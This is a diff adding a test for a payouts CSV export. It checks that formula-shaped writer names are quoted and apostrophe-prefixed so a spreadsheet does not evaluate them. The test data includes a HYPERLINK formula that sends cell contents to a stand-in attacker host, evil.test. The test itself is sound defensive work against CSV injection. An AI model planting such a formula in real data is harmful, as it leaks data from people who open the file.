@@ -444,6 +444,45 @@ describe('money operations', () => {
     expect(rows[1]).toContain('4000');
   });
 
+  it('opens a formula-shaped writer name as text instead of running it', async () => {
+    const finance = await staff('FINANCE');
+    const writer = await registerUser(app, { role: 'WRITER' });
+    const sneaky = '=HYPERLINK("http://evil.test/?x="&A1,"Click")';
+    const mention = '@SUM(1+1)';
+    await prisma.user.update({ where: { id: writer.id }, data: { displayName: sneaky } });
+    const second = await registerUser(app, { role: 'WRITER', displayName: mention });
+    for (const author of [writer, second]) {
+      await prisma.payoutRequest.create({
+        data: {
+          authorId: author.id,
+          coins: 40000,
+          grossCoins: 40000,
+          tdsCoins: 4000,
+          netCoins: 36000,
+          status: 'PAID',
+          bankAccountMasked: 'XXXX1234',
+          ifsc: 'HDFC0001',
+          accountHolderName: 'Writer On File',
+          utr: 'UTR12345',
+          processedAt: new Date(),
+        },
+      });
+    }
+
+    const res = await app.inject({
+      method: 'GET',
+      url: '/admin/exports/payouts.csv',
+      headers: finance.auth,
+    });
+    expect(res.statusCode).toBe(200);
+    // Quoted, apostrophe-prefixed: Excel shows the name, never evaluates it.
+    expect(res.body).toContain(`"'=HYPERLINK(""http://evil.test/?x=""&A1,""Click"")"`);
+    expect(res.body).toContain(`"'@SUM(1+1)"`);
+    expect(res.body).not.toMatch(/"(?:=HYPERLINK|@SUM)/);
+    // Amounts are numbers we produced, so they must not gain an apostrophe.
+    expect(res.body).toContain(',"40000","4000","36000",');
+  });
+
   it('logs every settlement run, even an empty one', async () => {
     const finance = await staff('FINANCE');
     const run = await app.inject({
